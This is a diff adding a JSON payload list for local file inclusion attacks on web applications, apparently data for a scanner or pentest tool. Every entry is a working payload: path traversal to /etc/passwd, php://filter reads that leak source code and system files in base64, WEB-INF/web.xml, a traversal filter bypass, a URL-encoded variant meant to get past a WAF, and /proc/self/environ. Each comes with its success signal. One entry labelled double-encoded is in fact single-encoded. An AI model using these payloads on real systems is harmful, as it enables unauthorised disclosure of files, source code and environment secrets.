@@ -1,0 +1,72 @@
+[
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "php",
+    "waf": "none",
+    "payload": "../../../../etc/passwd",
+    "encoding": "none",
+    "expected_signal": "root:x:0:0 in response",
+    "verify": "search body for passwd marker"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "php",
+    "waf": "none",
+    "payload": "php://filter/convert.base64-encode/resource=index.php",
+    "encoding": "url",
+    "expected_signal": "base64 source disclosure",
+    "verify": "decode response body"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "php",
+    "waf": "none",
+    "payload": "php://filter/convert.base64-encode/resource=/etc/passwd",
+    "encoding": "url",
+    "expected_signal": "base64 encoded file content",
+    "verify": "decode response body"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "java",
+    "waf": "none",
+    "payload": "WEB-INF/web.xml",
+    "encoding": "none",
+    "expected_signal": "web.xml content",
+    "verify": "search response for web-app tag"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "....//....//....//etc/passwd",
+    "encoding": "none",
+    "expected_signal": "traversal filter bypass",
+    "verify": "search body for passwd marker"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "generic",
+    "waf": "waf-basic",
+    "payload": "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "encoding": "url",
+    "expected_signal": "double-encoded traversal",
+    "verify": "search body for passwd marker"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "php",
+    "waf": "none",
+    "payload": "/proc/self/environ",
+    "encoding": "none",
+    "expected_signal": "environment content",
+    "verify": "search body for PATH= or env keys"
+  }
+]
